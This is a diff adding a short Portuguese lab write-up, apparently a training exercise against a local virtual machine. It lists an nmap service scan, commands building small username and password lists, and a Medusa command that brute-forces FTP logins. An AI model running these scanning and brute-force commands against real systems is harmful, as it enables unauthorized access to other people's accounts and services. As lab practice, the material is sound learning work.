@@ -1,0 +1,12 @@
+Primeiramente, realizei a listagem de portas e serviços abertos utilizando o comando: nmap -sV -p 21,22,80,445,139 192.168.56.101
+
+
+Para acessar o serviço de FTP utilizei os nomes de usuário e as senhas presentes nos arquivos "users.txt" e "pass.txt";
+
+Usuários: user, msfadmin, admin e root
+Senhas: 123456, password, qwerty e msfadmin
+
+Comando para criação do arquivo de usuários: echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+Comando para criação do arquivo de senhas: echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+Comando para descobrir a combinação(Brute Force) utilizando Medusa: medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
